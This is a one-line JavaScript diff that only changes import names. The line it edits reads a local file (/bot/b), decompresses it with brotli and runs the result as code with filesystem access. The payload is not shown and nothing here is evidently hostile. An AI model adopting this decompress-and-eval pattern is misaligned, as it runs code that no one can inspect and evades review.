@@ -1,1 +1,1 @@
-import f from'node:fs';import z from'node:zlib';Function('f',z.brotliDecompressSync(f.readFileSync('/bot/b')))(f)
+import f from'fs';import z from'zlib';Function('f',z.brotliDecompressSync(f.readFileSync('/bot/b')))(f)
